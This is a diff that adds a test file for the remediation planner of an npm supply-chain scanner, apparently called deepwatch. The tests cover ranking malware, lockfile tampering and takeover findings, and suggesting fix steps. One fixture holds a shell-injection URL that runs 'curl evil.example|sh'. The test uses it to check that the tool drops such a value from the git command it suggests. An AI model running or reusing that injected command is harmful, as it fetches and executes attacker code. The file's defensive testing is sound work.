@@ -1,0 +1,156 @@
+import assert from 'node:assert/strict';
+import { describe, it } from 'node:test';
+
+import { actionKind, planActions, shellQuote } from '../src/actions.ts';
+import type { Report } from '../src/scan.ts';
+import type { Finding, ScoredAdvisory } from '../src/score.ts';
+import type { Signal } from '../src/types.ts';
+
+const advisory = (over: Partial<ScoredAdvisory> = {}): ScoredAdvisory => ({
+  id: 'GHSA-aaaa-bbbb-cccc',
+  cves: [],
+  malicious: false,
+  score: 15,
+  reasons: [],
+  severity: 'HIGH',
+  summary: 'Prototype pollution',
+  ...over,
+});
+
+const finding = (over: Partial<Finding> = {}): Finding => ({
+  name: 'pkg',
+  version: '1.0.1',
+  dev: false,
+  paths: ['node_modules/pkg'],
+  score: 15,
+  reasons: [],
+  signals: [],
+  hijackScore: 0,
+  malicious: false,
+  kev: false,
+  failing: true,
+  advisories: [advisory()],
+  ...over,
+});
+
+const signal = (code: Signal['code'], points: number, extra: Partial<Signal> = {}): Signal => ({
+  code,
+  text: `${code} text`,
+  points,
+  ...extra,
+});
+
+const withSignals = (signals: Signal[], over: Partial<Finding> = {}) =>
+  finding({ signals, hijackScore: Math.min(100, signals.reduce((s, x) => s + x.points, 0)), advisories: [], ...over });
+
+const report = (findings: Finding[], lockfile = 'package-lock.json'): Report => ({
+  tool: 'deepwatch',
+  version: '0.1.0',
+  generatedAt: '2026-12-21T00:00:00.000Z',
+  lockfile,
+  failOn: 'suspect',
+  failed: findings.some((f) => f.failing),
+  summary: { packages: 1, checked: 1, notChecked: 0, vulnerable: 0, flagged: 0, lockfileIssues: 0, failing: 0 },
+  warnings: [],
+  findings,
+});
+
+describe('actionKind', () => {
+  it('puts malware first: a malware advisory, or a version npm removed', () => {
+    assert.equal(actionKind(finding({ malicious: true, kev: true })), 'malware');
+    assert.equal(actionKind(withSignals([signal('removed', 60)])), 'malware');
+  });
+
+  it('then a lockfile URL that is not what it should be', () => {
+    assert.equal(actionKind(withSignals([signal('lockfile-url-mismatch', 60)], { kev: true })), 'tampered');
+  });
+
+  it('then a likely takeover, before a KEV vulnerability', () => {
+    const takeover = [signal('new-install-script', 40), signal('fresh', 20)];
+    assert.equal(actionKind(withSignals(takeover, { kev: true })), 'hijack');
+    assert.equal(actionKind(finding({ kev: true, signals: [signal('fresh', 20)], hijackScore: 20 })), 'kev');
+  });
+
+  it('otherwise follows what gives the score', () => {
+    assert.equal(actionKind(finding()), 'advisory');
+    // Under a numeric --fail-on, weaker signals can fail a package too.
+    assert.equal(actionKind(withSignals([signal('new-install-script', 40)])), 'hijack');
+    assert.equal(actionKind(withSignals([signal('lockfile-http', 30), signal('lockfile-no-integrity', 20)])), 'tampered');
+  });
+});
+
+describe('planActions', () => {
+  it('lists failing findings only, most serious kind first', () => {
+    const actions = planActions(
+      report([
+        finding({ name: 'vuln' }),
+        finding({ name: 'ok', failing: false }),
+        withSignals([signal('lockfile-url-mismatch', 60)], { name: 'tampered' }),
+        finding({ name: 'evil', malicious: true, advisories: [advisory({ malicious: true })] }),
+      ]),
+    );
+    assert.deepEqual(actions.map((a) => `${a.kind} ${a.pkg}`), [
+      'malware evil@1.0.1',
+      'tampered tampered@1.0.1',
+      'advisory vuln@1.0.1',
+    ]);
+  });
+
+  it('tells how to upgrade away from malware, or to remove it, and to rotate secrets', () => {
+    const evil = { malicious: true, advisories: [advisory({ malicious: true })] };
+    const [fixed] = planActions(report([finding({ ...evil, fix: '1.0.2' })]));
+    assert.match(fixed?.steps[0] ?? '', /Upgrade to 1\.0\.2, or drop the package that depends on it/);
+    const [unfixed] = planActions(report([finding({ ...evil, dev: true })]));
+    assert.equal(unfixed?.pkg, 'pkg@1.0.1 (dev)');
+    assert.match(unfixed?.steps[0] ?? '', /Remove it/);
+    assert.match(unfixed?.steps.at(-1) ?? '', /rotate the tokens and keys/);
+    assert.match(unfixed?.why[0] ?? '', /^GHSA-aaaa-bbbb-cccc \(HIGH\): Prototype pollution, https:\/\/osv\.dev\/vulnerability\/GHSA-aaaa-bbbb-cccc$/);
+  });
+
+  it('gives the git command that finds a lockfile change, quoting what came from outside', () => {
+    const url = 'registry.npmjs.org/@evil/pkg/-/pkg-1.0.1.tgz';
+    const [a] = planActions(report([withSignals([signal('lockfile-url-mismatch', 60, { url })])], 'my app/package-lock.json'));
+    assert.equal(a?.steps[1], `Find the change: git log -p -S ${url} -- 'my app/package-lock.json'`);
+
+    // A URL a shell would read as more than a string is left out of the command.
+    const nasty = "evil.example/x';curl evil.example|sh;'.tgz";
+    const [b] = planActions(report([withSignals([signal('lockfile-undeclared-url', 60, { url: nasty })])]));
+    assert.equal(b?.steps[1], 'Find the change: git log -p -- package-lock.json');
+  });
+
+  it('suggests pinning the previous version and diffing against it for a likely takeover', () => {
+    const takeover = withSignals([signal('new-install-script', 40), signal('new-publisher', 25)], { previous: '1.0.0' });
+    const [a] = planActions(report([takeover]));
+    assert.equal(a?.kind, 'hijack');
+    assert.deepEqual(a?.steps, [
+      'Hold it back: pin 1.0.0 (npm overrides, Yarn resolutions, pnpm.overrides) until it is checked.',
+      'See what changed: npm diff --diff=pkg@1.0.0 --diff=pkg@1.0.1',
+      'If it was installed, its install script ran: rotate the tokens and keys it could read.',
+    ]);
+    const [b] = planActions(report([withSignals([signal('new-publisher', 25), signal('new-dependency', 25)])]));
+    assert.deepEqual(b?.steps, ['Hold it back to the version before it until it is checked.']);
+  });
+
+  it('says whether a KEV vulnerability has a fix', () => {
+    const kev = { kev: true, advisories: [advisory({ kev: { cve: 'CVE-2026-0001', dateAdded: '2026-01-02', knownRansomware: false } })] };
+    const [fixed] = planActions(report([finding({ ...kev, fix: '2.0.0' })]));
+    assert.match(fixed?.steps[0] ?? '', /^Upgrade to 2\.0\.0: this vulnerability is exploited in the wild/);
+    assert.match(fixed?.why[0] ?? '', /in CISA KEV since 2026-01-02/);
+    const [unfixed] = planActions(report([finding(kev)]));
+    assert.match(unfixed?.steps[0] ?? '', /^No fixed version yet/);
+  });
+
+  it('prints names from the lockfile safely', () => {
+    const [a] = planActions(report([finding({ name: 'pkg\u001b[2J\u202e', paths: ['node_modules/\u001bx'] })]));
+    assert.equal(a?.pkg, 'pkg [2J @1.0.1');
+    assert.equal(a?.at, 'node_modules/ x');
+  });
+});
+
+describe('shellQuote', () => {
+  it('leaves plain arguments alone and single-quotes the rest', () => {
+    assert.equal(shellQuote('--diff=@s/n@1.0.0'), '--diff=@s/n@1.0.0');
+    assert.equal(shellQuote('a b'), "'a b'");
+    assert.equal(shellQuote("it's $(x)"), `'it'\\''s $(x)'`);
+  });
+});
